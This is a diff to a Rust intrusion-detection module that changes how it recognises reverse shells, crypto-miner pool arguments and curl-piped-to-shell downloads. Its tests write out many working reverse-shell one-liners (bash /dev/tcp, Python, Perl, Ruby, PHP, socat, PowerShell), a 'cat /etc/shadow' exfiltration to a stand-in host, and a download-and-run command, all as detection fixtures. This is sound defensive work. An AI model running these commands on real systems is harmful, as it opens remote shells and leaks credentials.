@@ -2,7 +2,10 @@
 //! like an intruder (reverse shells, shells spawned by services, attack
 //! tools, execution from world-writable or deleted paths, ...).
 
+use super::extended::code::{self, Given};
+use super::extended::secrets::names::reads_text;
 use super::extended::{same_program, without_numbers};
+use super::line::{self, Sockets};
 use super::windows::commands;
 use super::{memory, same_key, shells};
 use crate::config::Config;
@@ -1187,88 +1190,125 @@ const RUNS_WHAT_CAME: &[&str] = &[
     "/bin/",
     "`",
 ];
+const RUBY_RUNS: &[&str] = &["%x", "open3", "pty."];
+/// (`eval { ... }` catches errors.)
+const PERL_RUNS: &[&str] = &[
+    "exec",
+    "system",
+    "`",
+    "qx",
+    "eval $",
+    "eval <",
+    "open(stdin",
+    "open stdin",
+    "fdopen",
+];
+const PYTHON_RUNS: &[&str] = &[
+    "subprocess",
+    "pty.",
+    "dup2",
+    "/bin/",
+    "popen",
+    "system(",
+    "exec(",
+    "execl",
+    "execv",
+    "spawn",
+    "getoutput",
+    "eval(",
+];
+/// How Python joins its socket to what it starts. Without one of these it
+/// connects and starts something, as when it waits for a database.
+const PYTHON_JOINS: &[&str] = &[
+    "recv", "makefile", "fileno", "dup2", "stdin", "pty.", "<&", ">&",
+];
 
-/// Returns a description when the command line looks like a reverse shell.
-/// `cmdline` is the raw command line: netcat's `-c`/`-e` (run a program) and
-/// `-C` (send CRLF) differ only in case.
-pub fn reverse_shell(name: &str, cmdline: &str) -> Option<&'static str> {
-    let c = cmdline.to_ascii_lowercase();
-    let has = |s: &str| c.contains(s);
-    if (has("/dev/tcp/") || has("/dev/udp/"))
-        && (has(">&") || has("<>") || has("<&"))
-        && !asks_this_host(&c)
-    {
-        return Some("shell redirected to a /dev/tcp network socket");
-    }
-    let raw = |s: &str| cmdline.contains(s);
-    if matches!(
-        name,
-        "nc" | "ncat" | "netcat" | "nc.traditional" | "nc.openbsd"
-    ) && (raw(" -e ") || raw(" -c ") || has("--exec") || has("--sh-exec"))
-    {
-        return Some("netcat running a program for a remote peer");
-    }
-    if has("mkfifo") && (has_cmd(&c, "nc") || has_cmd(&c, "ncat") || has_cmd(&c, "telnet")) {
-        return Some("named-pipe netcat shell");
-    }
-    if has("socat")
+/// Does this program join a shell to the network, going by what it was given?
+/// `sent_on`: what it prints goes to a shell.
+fn joins_a_shell(program: &str, args: &[&str], sent_on: bool) -> Option<&'static str> {
+    let given = args.join(" ").to_ascii_lowercase();
+    let has = |s: &str| given.contains(s);
+    let any = |words: &[&str]| words.iter().any(|w| given.contains(w));
+    if program.starts_with("socat")
         && (has("exec:") || has("system:"))
-        && (has("tcp") || has("openssl") || has("udp"))
+        && any(&["tcp", "openssl", "udp"])
     {
         return Some("socat bridging a program to the network");
     }
-    // Interpreter one-liners: only when the process is that interpreter or a
-    // shell wrapping it, so an editor or grep with these words is ignored.
-    // A socket alone is a question about the network, as in a health check. A
-    // shell needs a program at its end as well, and that has to be named in
-    // the interpreter's code: before it stands the shell that wraps it, whose
-    // own path is often "/bin/sh".
-    let code = |interp: &str| {
-        let at = c.find(interp)?;
-        (name.starts_with(interp) || is_shell(name)).then(|| &c[at..])
+    // Without its stream, or the socket below it, only the port is tried.
+    if matches!(program, "powershell" | "pwsh")
+        && has("net.sockets.tcpclient")
+        && any(&["getstream", ".client"])
+    {
+        return Some("PowerShell TCP client shell");
+    }
+    // Only code from the command line: what a script is given is text. And a
+    // socket alone is a question about the network, as in a health check. A
+    // shell needs a program at its end as well.
+    let Some((Given::Code(_), _)) = code::given(program, args) else {
+        return None;
     };
-    let any = |code: &str, words: &[&str]| words.iter().any(|w| code.contains(w));
-    if code("python").is_some_and(|code| {
-        has("socket") && any(code, &["subprocess", "pty.spawn", "dup2", "/bin/sh"])
-    }) {
+    let is = |interpreter: &str| program.starts_with(interpreter);
+    if is("python") && has("socket") && (sent_on || any(PYTHON_RUNS) && any(PYTHON_JOINS)) {
         return Some("python socket shell one-liner");
     }
-    if code("perl").is_some_and(|code| has("socket") && any(code, &["exec", "open(stdin"])) {
+    if is("perl") && has("socket") && (sent_on || any(PERL_RUNS)) {
         return Some("perl socket shell one-liner");
     }
-    if code("php").is_some_and(|code| has("fsockopen") && any(code, RUNS_WHAT_CAME)) {
+    if is("php") && has("fsockopen") && (sent_on || any(RUNS_WHAT_CAME)) {
         return Some("php socket shell one-liner");
     }
-    if code("ruby").is_some_and(|code| has("tcpsocket") && any(code, RUNS_WHAT_CAME)) {
+    if is("ruby") && has("tcpsocket") && (sent_on || any(RUNS_WHAT_CAME) || any(RUBY_RUNS)) {
         return Some("ruby socket shell one-liner");
-    }
-    // Without its stream, or the socket below it, only the port is tried.
-    if has("net.sockets.tcpclient") && (has("getstream") || has(".client")) {
-        return Some("PowerShell TCP client shell");
     }
     None
 }
 
-/// Does `c`, which uses the shell's own sockets, only ask a service of this
-/// host something? Images without curl do that to see whether they are well:
-/// `exec 3<>/dev/tcp/127.0.0.1/9000; echo -e 'GET /health' >&3; cat <&3`. A
-/// shell that is given to the other end is something else also here, where a
-/// tunnel may lead on.
-fn asks_this_host(c: &str) -> bool {
-    let here = |rest: &str| {
-        ["127.", "localhost/", "::1/", "0.0.0.0/"]
-            .iter()
-            .any(|h| rest.starts_with(h))
+/// Returns a description when the command line looks like a reverse shell.
+/// `cmdline` is the raw command line: netcat's `-c`/`-e` (run a program) and
+/// `-C` (send CRLF) differ only in case.
+///
+/// Only a shell runs such a line, and only what is not in quotes there, and
+/// only the program itself understands such arguments. Any other is given
+/// text: somebody looks for `bash -i >& /dev/tcp/...` in the documents of an
+/// application.
+pub fn reverse_shell(name: &str, cmdline: &str) -> Option<&'static str> {
+    let words: Vec<&str> = cmdline.split_whitespace().collect();
+    let raw = |s: &str| cmdline.contains(s);
+    if matches!(
+        name,
+        "nc" | "ncat" | "netcat" | "nc.traditional" | "nc.openbsd"
+    ) && (raw(" -e ") || raw(" -c ") || raw("--exec") || raw("--sh-exec"))
+    {
+        return Some("netcat running a program for a remote peer");
+    }
+    // (`bash-static`, `ksh93`. What ssh is given, a shell on the other side
+    // runs.)
+    let shell = unix_shell(name) || ["bash", "ksh"].iter().any(|s| name.starts_with(s));
+    let text = match name {
+        "ssh" => cmdline,
+        "cmd" => cmdline.split_once("/c ").or(cmdline.split_once("/C "))?.1,
+        _ if shell => line::of_shell(cmdline)?,
+        _ => return joins_a_shell(name, words.get(1..)?, false),
     };
-    ["/dev/tcp/", "/dev/udp/"]
+    let redirects = [">&", "<>", "<&"].iter().any(|r| text.contains(r));
+    match line::sockets(text) {
+        Sockets::Runs => return Some("shell redirected to a /dev/tcp network socket"),
+        Sockets::Talks if redirects => {
+            return Some("shell redirected to a /dev/tcp network socket")
+        }
+        _ => {}
+    }
+    let c = line::without_text(text).to_ascii_lowercase();
+    if c.contains("mkfifo") && ["nc", "ncat", "telnet"].iter().any(|n| has_cmd(&c, n)) {
+        return Some("named-pipe netcat shell");
+    }
+    line::programs(text)
         .iter()
-        .flat_map(|dev| c.match_indices(dev).map(|(i, _)| &c[i + dev.len()..]))
-        .all(here)
-        && ![
-            "sh -i", "0>&", "0<&", "0<>", " read", "sh <", "sh>", "sh >", "sh 0", "$(",
-        ]
-        .iter()
-        .any(|sign| c.contains(sign))
+        .find_map(|(program, args, sent_on)| {
+            let args: Vec<&str> = args.iter().map(String::as_str).collect();
+            joins_a_shell(program, &args, *sent_on)
+        })
 }
 
 /// The words of the command `text` begins with, up to where that command
@@ -1495,7 +1535,12 @@ pub fn lolbin(name: &str, cmdline: &str) -> Option<&'static str> {
         "bitsadmin" if has("/transfer") => return Some("bitsadmin download"),
         _ => {}
     }
-    if is_shell(name) || name == "curl" || name == "wget" {
+    // (What curl or a script is given is no command, and neither is what
+    // stands in quotes: it can be what a visitor typed.)
+    if unix_shell(name) {
+        return piped_code(&line::without_text(line::of_shell(cmdline)?));
+    }
+    if is_shell(name) {
         return piped_code(cmdline);
     }
     None
@@ -1671,10 +1716,47 @@ pub(super) fn base(rule: &str, sev: Severity, title: String, p: &ProcInfo) -> Fi
         .ev("user", &p.user)
 }
 
+/// Is it told to mine for a pool? Programs that read or pass on text can be
+/// given such an address by whoever looks for it.
+fn joins_a_pool(name: &str, p: &ProcInfo) -> bool {
+    const POOL: &[&str] = &["stratum+tcp://", "stratum+ssl://"];
+    const OPTIONS: &[&str] = &[
+        "-o",
+        "-p",
+        "-f",
+        "-url",
+        "--url",
+        "-pool",
+        "--pool",
+        "--server",
+        "-uri",
+        "--uri",
+        "--stratum",
+        "--host",
+    ];
+    let named = |w: &str| POOL.iter().any(|s| w.to_ascii_lowercase().starts_with(s));
+    let text = || is_shell(name) || reads_text(name);
+    if !POOL
+        .iter()
+        .any(|s| p.cmdline.to_ascii_lowercase().contains(s))
+        || text()
+    {
+        return false;
+    }
+    let args = real_arguments(p);
+    let args = args.unwrap_or_else(|| p.cmdline.split_whitespace().map(str::to_string).collect());
+    let option = |w: &str| OPTIONS.contains(&w.to_ascii_lowercase().as_str());
+    args.len() == 2 && named(&args[1])
+        || args.windows(2).any(|w| option(&w[0]) && named(&w[1]))
+        || (args.iter()).any(|w| {
+            w.split_once('=')
+                .is_some_and(|(o, to)| option(o) && named(to))
+        })
+}
+
 /// Does `proc.attack_tool` report this program, and how bad is that?
 pub(super) fn attack_tool(p: &ProcInfo, cfg: &Config) -> Option<Severity> {
     let (name, tool_name) = (norm_name(&p.name), norm_name(basename(&p.exe)));
-    let c = p.cmdline.to_ascii_lowercase();
     let extra_bad = cfg.detect.bad_process_names.iter().any(|b| {
         let b = norm_name(b);
         b == name || b == tool_name
@@ -1682,8 +1764,7 @@ pub(super) fn attack_tool(p: &ProcInfo, cfg: &Config) -> Option<Severity> {
     if extra_bad
         || matches_any(&name, TOOLS_CRITICAL)
         || matches_any(&tool_name, TOOLS_CRITICAL)
-        || c.contains("stratum+tcp://")
-        || c.contains("stratum+ssl://")
+        || joins_a_pool(&name, p)
     {
         return Some(Severity::Critical);
     }
@@ -5097,6 +5178,39 @@ mod tests {
             ("sh", "/bin/sh -c php -r '$s=fsockopen(\"203.0.113.5\",1);while($c=fgets($s))fputs($s,`$c`);'"),
             ("ruby", "ruby -rsocket -e c=TCPSocket.new(\"203.0.113.5\",1);while(l=c.gets);IO.popen(l,\"r\"){|io|c.print io.read}end"),
             ("sh", "/bin/sh -c /usr/bin/python3 -c 'import socket,os;s=socket.create_connection((\"203.0.113.5\",1));os.system(\"/bin/sh <&3 >&3\")'"),
+            ("sh", "/bin/sh -c python3 -c 'import socket,os;s=socket.create_connection((\"203.0.113.5\",443));[s.send(os.popen(s.recv(999).decode()).read().encode()) for _ in iter(int,1)]'"),
+            ("sh", "/bin/sh -c python3 -c 'import socket;exec(socket.create_connection((\"203.0.113.5\",443)).recv(9999))'"),
+            ("sh", "/bin/sh -c python3 -c 'import socket,os;s=socket.create_connection((\"203.0.113.5\",443));os.system(\"bash <&3 >&3 2>&3\")'"),
+            ("sh", "/bin/sh -c python3 -c 'import socket,os;s=socket.socket();s.connect((\"203.0.113.5\",443));s.set_inheritable(True);os.execl(\"/bin/bash\",\"bash\",\"-c\",\"exec bash <&3 >&3 2>&3\")'"),
+            ("python3.12", "python3.12 -c import socket;print(1);exec(socket.create_connection((\"203.0.113.5\",443)).makefile().read())"),
+            ("sh", "sh -c python3 -c 'import socket;print(socket.create_connection((\"203.0.113.5\",443)).recv(999).decode())' | tee x | sh"),
+            ("ruby", "ruby -rsocket -e c=TCPSocket.new(\"203.0.113.5\",443);while(l=c.gets);c.print %x(#{l});end"),
+            ("ruby", "ruby -rsocket -ropen3 -e c=TCPSocket.new(\"203.0.113.5\",443);while(l=c.gets);c.print Open3.capture2e(l)[0];end"),
+            ("sh", "sh -c ruby -rsocket -e 'puts TCPSocket.new(\"203.0.113.5\",443).read' | bash"),
+            ("sh", "sh -c php -r 'echo stream_get_contents(fsockopen(\"203.0.113.5\",443));' | sh"),
+            ("sh", "sh -c exec perl -MIO::Socket -e '$c=new IO::Socket::INET(PeerAddr,\"203.0.113.5:443\");while(<$c>){print $c `$_`}'"),
+            // This name belongs to whoever owns the domain.
+            ("bash", "bash -c exec 5<>/dev/tcp/127.evil.example/443;bash<&5 >&5 2>&5"),
+            ("bash", "bash -c exec </dev/tcp/127.evil.example/443 >&0 2>&0;bash"),
+            ("bash", "bash -c exec 5<>/dev/tcp/127.evil.example/443; cat /etc/shadow >&5"),
+            ("bash", "bash -c . /dev/tcp/127.evil.example/443 <&1"),
+            ("bash", "bash -c exec 5<>/dev/tcp/127.0.0.1/8443;bash<&5 >&5 2>&5"),
+            ("bash", "bash -c exec 5<>/dev/tcp/127.0.0.1/8443; cat <&5 | xargs -I{} {} >&5"),
+            ("bash", "bash -c source <(cat <&5) 5<>/dev/tcp/127.0.0.1/443"),
+            ("bash", "bash -c exec {s}<>/dev/tcp/127.0.0.1/8443; eval \"$(cat <&$s)\""),
+            ("bash", "bash -c exec 3<>/dev/tcp/127.0.0.1/8443; $(head -1 <&3) >&3"),
+            ("bash", "bash -c exec 3<>/dev/tcp/127.0.0.1/8443; while read -u3 l; do bash -c \"$l\" >&3; done"),
+            ("bash", "bash -c (cat; sh -i) <>/dev/tcp/127.0.0.1/8443 >&0"),
+            ("bash", "bash -c D=/dev/tcp/203.0.113.5/443; bash -i >&$D 0>&1"),
+            ("bash", "bash -c true & bash -c 'bash -i >& /dev/tcp/203.0.113.5/443 0>&1'"),
+            ("sh", "sh -c echo 'bash -i >& /dev/tcp/203.0.113.5/443 0>&1' | bash"),
+            ("sh", "sh -c bash <<< 'bash -i >& /dev/tcp/203.0.113.5/443 0>&1'"),
+            ("bash", "bash -lc bash -i >& /dev/tcp/203.0.113.5/443 0>&1"),
+            ("bash-static", "bash-static -c bash-static -i >& /dev/tcp/203.0.113.5/443 0>&1"),
+            ("bash", "bash -c (echo > /dev/tcp/203.0.113.5/443) >/dev/null 2>&1 && sh -i >& /dev/tcp/203.0.113.5/443 0>&1"),
+            ("ssh", "ssh web2 bash -i >& /dev/tcp/203.0.113.5/443 0>&1"),
+            ("sh", "sh -c nohup socat exec:'bash -li',pty tcp:203.0.113.5:443 &"),
+            ("cmd.exe", "cmd.exe /c powershell -nop -c \"$c = New-Object Net.Sockets.TCPClient('203.0.113.5',443);$s = $c.GetStream()\""),
         ] {
             let f = evaluate(&named(10, 1, name, cmd), &[], &cfg);
             let rs: Vec<_> = f.iter().filter(|f| f.rule == "proc.reverse_shell").collect();
@@ -5194,6 +5308,36 @@ mod tests {
                 "bash",
                 "bash -c exec 3<>/dev/tcp/127.0.0.1/9000; echo -e 'GET /health/ready HTTP/1.1\\r\\n\\r\\n' >&3; cat <&3 | grep -iq up",
             ),
+            ("bash", "bash -c { printf 'HEAD /health/ready HTTP/1.0\\r\\n\\r\\n' >&0; grep 'HTTP/1.0 200'; } 0<>/dev/tcp/localhost/9000"),
+            ("bash", "bash -c { printf >&3 'GET /realms/master HTTP/1.0\\r\\n\\r\\n'; cat <&3; } 3<>/dev/tcp/127.0.0.1/8080 | head -1 | grep 200"),
+            ("bash", "bash -c exec 3<>/dev/tcp/127.0.0.1/6379; echo PING >&3; read -t 2 -u 3 a; [[ $a == +PONG ]]"),
+            ("bash", "bash -c exec 3<>/dev/tcp/127.0.0.1/80; echo 'GET /' >&3; a=$(cat <&3); echo \"$a\" | grep -q ok"),
+            // Does a port of another machine answer?
+            ("bash", "bash -c until (echo > /dev/tcp/db/5432) >/dev/null 2>&1; do sleep 1; done; exec node server.js"),
+            ("bash", "bash -c until echo > /dev/tcp/db/5432; do sleep 1; done 2>&1; exec sh /run.sh"),
+            ("bash", "bash -c timeout 1 bash -c '</dev/tcp/db/5432' >/dev/null 2>&1 && echo up"),
+            ("bash", "bash -c timeout 1 bash -c \"</dev/tcp/$DB_HOST/5432\" >/dev/null 2>&1 || exit 1"),
+            ("bash", "bash -c cat < /dev/null > /dev/tcp/192.0.2.10/22 2>&1"),
+            ("bash", "bash -c (exec 3<>/dev/tcp/db/5432) 2>/dev/null && exec 3>&- && exec bash /run.sh"),
+            ("bash", "bash -c while ! timeout 1 bash -c 'echo > /dev/tcp/db/5432' 2>&1; do sleep 1; done; exec gunicorn app"),
+            ("bash", "bash -c (echo > /dev/tcp/127.0.0.1/5432) >/dev/null 2>&1 && echo up"),
+            ("sh", "sh -c python3 -c \"import socket,subprocess;socket.create_connection(('db',5432)).close();subprocess.run(['alembic','upgrade','head'])\""),
+            ("python3", "python3 -c import socket, subprocess; print(socket.gethostname(), subprocess.check_output(['uptime']))"),
+            ("sh", "sh -c perl -MIO::Socket -e 'eval { IO::Socket::INET->new(\"db:1\") or die }; exit($@ ? 1 : 0)'"),
+            ("php", "php -r $s=@fsockopen(\"db\",3306);exit(empty($s)?1:0);"),
+            // Text that somebody looks for, or writes.
+            ("grep", "grep -rn -- bash -i >& /dev/tcp/203.0.113.5/443 0>&1 /srv/shop"),
+            ("grep", "grep -rn -- socat exec:/bin/sh tcp:203.0.113.5:443 /srv/shop"),
+            ("grep", "grep -rn -- mkfifo /tmp/f; nc 203.0.113.5 443 /srv/shop"),
+            ("grep", "grep -rn -- New-Object Net.Sockets.TCPClient('203.0.113.5',443).GetStream() /srv/shop"),
+            ("curl", "curl --data-binary socat exec:/bin/sh tcp:203.0.113.5:443 http://127.0.0.1/"),
+            ("sh", "sh -c grep -rn -- 'bash -i >& /dev/tcp/203.0.113.5/443 0>&1' /srv/shop | head"),
+            ("sh", "sh -c grep -rn -- \"rm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f\" /srv/shop"),
+            ("sh", "sh -c echo 'bash -i >& /dev/tcp/203.0.113.5/443 0>&1' | wc -c"),
+            ("sh", "sh -c echo 'socat exec:/bin/sh tcp:203.0.113.5:443' | wc -c"),
+            ("sh", "sh -c mail -s 'python3 -c import socket,subprocess;s.recv(1)' ops@example.com"),
+            ("bash", "bash /srv/shop/search.sh bash -i >& /dev/tcp/203.0.113.5/443 0>&1"),
+            ("python3", "python3 /srv/shop/search.py import socket,subprocess;s.recv(1)"),
         ] {
             let f = evaluate(&named(10, 1, name, cmd), &[], &cfg);
             assert!(f.is_empty(), "{} -> {:?}", cmd, rules(&f));
@@ -6190,6 +6334,29 @@ mod tests {
             &cfg,
         );
         assert!(fires(&f, "proc.attack_tool"));
+        let critical = |name: &str, cmd: &str| {
+            let f = evaluate(&named(10, 1, name, cmd), &[], &cfg);
+            f.iter().any(|f| f.severity == Severity::Critical)
+        };
+        for cmd in [
+            "x --url=stratum+tcp://pool:443",
+            "x -a rx -P stratum+tcp://w@pool:443",
+            "x stratum+tcp://pool:443",
+        ] {
+            assert!(critical("x", cmd), "{}", cmd);
+        }
+        // Somebody looks for such an address, or writes about it.
+        for (name, cmd) in [
+            ("grep", "grep -rno stratum+tcp://pool:443 /srv/docs"),
+            ("curl", "curl -d stratum+tcp://pool:443 http://127.0.0.1/"),
+            ("sh", "sh -c grep -rn 'stratum+tcp://pool' /srv/docs"),
+            (
+                "python3",
+                "python3 /srv/search.py stratum+tcp://pool:443 is what",
+            ),
+        ] {
+            assert!(!critical(name, cmd), "{}", cmd);
+        }
         for tool in ["linpeas", "chisel", "sqlmap", "hydra", "crackmapexec"] {
             let f = evaluate(&named(10, 1, tool, ""), &[], &cfg);
             assert_eq!(rules(&f), vec!["proc.attack_tool"], "{}", tool);
@@ -6826,9 +6993,22 @@ mod dropper_tests {
             "curl https://example.com/a | php -f /srv/parse.php",
             "curl https://example.com/a | perl -lne print",
             "curl https://example.com/a 2>/dev/null | sort>sh",
+            // Somebody looks for that, or writes it.
+            "echo 'curl http://203.0.113.5/x | sh' | wc -c",
+            "echo \"$(date) curl http://203.0.113.5/x | sh\" >> /srv/log",
+            "grep -rn -- 'sh <(curl http://203.0.113.5/x)' /srv/docs",
         ] {
             let line = format!("bash -c {}", line);
             assert_eq!(lolbin("bash", &line), None, "{}", line);
+        }
+        for (name, line) in [
+            (
+                "curl",
+                "curl -d curl http://203.0.113.5/x | sh http://127.0.0.1/",
+            ),
+            ("bash", "bash /srv/search.sh curl http://203.0.113.5/x | sh"),
+        ] {
+            assert_eq!(lolbin(name, line), None, "{}", line);
         }
     }
 
